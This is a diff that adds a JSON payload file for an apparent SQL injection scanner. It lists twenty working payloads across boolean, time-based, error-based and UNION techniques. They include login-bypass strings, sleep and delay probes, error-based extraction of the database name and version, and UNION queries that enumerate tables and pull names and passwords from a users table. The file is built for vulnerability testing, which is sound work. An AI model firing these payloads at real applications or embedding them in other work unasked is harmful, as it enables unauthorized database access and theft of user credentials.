@@ -1,0 +1,155 @@
+{
+  "metadata": {
+    "version": "1.0",
+    "description": "SQL Injection payloads for automated vulnerability testing",
+    "total_payloads": 20,
+    "techniques": ["boolean", "time", "error", "union"],
+    "source": "OWASP Testing Guide + Research Paper"
+  },
+  "payloads": {
+    "boolean": {
+      "description": "Boolean-based blind SQL injection - Manipulates WHERE clause logic",
+      "detection_method": "Compare response content/length between true and false conditions",
+      "payloads": [
+        {
+          "id": "BOOL-001",
+          "payload": "' OR '1'='1",
+          "description": "Classic always-true condition",
+          "expected_behavior": "Bypasses authentication or returns all records"
+        },
+        {
+          "id": "BOOL-002",
+          "payload": "' OR '1'='1' --",
+          "description": "Always-true with comment to ignore rest of query",
+          "expected_behavior": "Bypasses authentication, comments out password check"
+        },
+        {
+          "id": "BOOL-003",
+          "payload": "1' OR '1'='1' #",
+          "description": "Numeric context with MySQL comment syntax",
+          "expected_behavior": "Returns all records from table"
+        },
+        {
+          "id": "BOOL-004",
+          "payload": "1' AND '1'='2",
+          "description": "Always-false condition for differential analysis",
+          "expected_behavior": "Returns empty or different result than true condition"
+        },
+        {
+          "id": "BOOL-005",
+          "payload": "' OR 'x'='x",
+          "description": "Alternative string comparison",
+          "expected_behavior": "Evaluates to true, bypasses filters"
+        }
+      ]
+    },
+    "time": {
+      "description": "Time-based blind SQL injection - Uses database sleep functions",
+      "detection_method": "Measure response time delay (>5 seconds indicates vulnerability)",
+      "payloads": [
+        {
+          "id": "TIME-001",
+          "payload": "1' AND SLEEP(5) --",
+          "description": "MySQL SLEEP function with 5 second delay",
+          "expected_behavior": "Response delayed by ~5 seconds"
+        },
+        {
+          "id": "TIME-002",
+          "payload": "1' AND SLEEP(5) #",
+          "description": "MySQL SLEEP with hash comment",
+          "expected_behavior": "Response delayed by ~5 seconds"
+        },
+        {
+          "id": "TIME-003",
+          "payload": "1'; WAITFOR DELAY '0:0:5' --",
+          "description": "MSSQL time delay (5 seconds)",
+          "expected_behavior": "Response delayed by ~5 seconds on MSSQL"
+        },
+        {
+          "id": "TIME-004",
+          "payload": "1' AND (SELECT SLEEP(5)) --",
+          "description": "MySQL SLEEP in subquery",
+          "expected_behavior": "Response delayed by ~5 seconds"
+        },
+        {
+          "id": "TIME-005",
+          "payload": "1' OR IF(1=1, SLEEP(5), 0) --",
+          "description": "Conditional time delay",
+          "expected_behavior": "Response delayed by ~5 seconds if condition true"
+        }
+      ]
+    },
+    "error": {
+      "description": "Error-based SQL injection - Forces database to reveal information in error messages",
+      "detection_method": "Look for SQL syntax errors, database version, or schema info in response",
+      "payloads": [
+        {
+          "id": "ERR-001",
+          "payload": "1' AND updatexml(1,concat(0x7e,(SELECT version())),0) --",
+          "description": "MySQL updatexml() error extraction",
+          "expected_behavior": "Error message contains database version"
+        },
+        {
+          "id": "ERR-002",
+          "payload": "1' AND extractvalue(1,concat(0x7e,(SELECT database()))) --",
+          "description": "MySQL extractvalue() for database name",
+          "expected_behavior": "Error message contains database name"
+        },
+        {
+          "id": "ERR-003",
+          "payload": "1' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT((SELECT database()),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a) --",
+          "description": "MySQL double query error injection",
+          "expected_behavior": "Error reveals database name"
+        },
+        {
+          "id": "ERR-004",
+          "payload": "1' AND GTID_SUBSET(CONCAT((SELECT database())),1) --",
+          "description": "MySQL GTID_SUBSET error injection",
+          "expected_behavior": "Error reveals database name"
+        },
+        {
+          "id": "ERR-005",
+          "payload": "1'",
+          "description": "Simple syntax error trigger",
+          "expected_behavior": "SQL syntax error reveals injection point"
+        }
+      ]
+    },
+    "union": {
+      "description": "Union-based SQL injection - Appends additional SELECT to extract data",
+      "detection_method": "Check for injected data appearing in response (version, tables, columns)",
+      "payloads": [
+        {
+          "id": "UNION-001",
+          "payload": "1' UNION SELECT null,null --",
+          "description": "Basic union with 2 columns",
+          "expected_behavior": "No error = correct column count"
+        },
+        {
+          "id": "UNION-002",
+          "payload": "1' UNION SELECT version(),database() --",
+          "description": "Extract MySQL version and database name",
+          "expected_behavior": "Response contains version and database name"
+        },
+        {
+          "id": "UNION-003",
+          "payload": "1' UNION SELECT user(),@@version --",
+          "description": "Extract current user and version",
+          "expected_behavior": "Response contains username and MySQL version"
+        },
+        {
+          "id": "UNION-004",
+          "payload": "1' UNION SELECT table_name,null FROM information_schema.tables WHERE table_schema=database() --",
+          "description": "Enumerate tables in current database",
+          "expected_behavior": "Response lists table names"
+        },
+        {
+          "id": "UNION-005",
+          "payload": "1' UNION SELECT first_name,password FROM users --",
+          "description": "Extract user credentials from users table",
+          "expected_behavior": "Response contains usernames and password hashes"
+        }
+      ]
+    }
+  }
+}
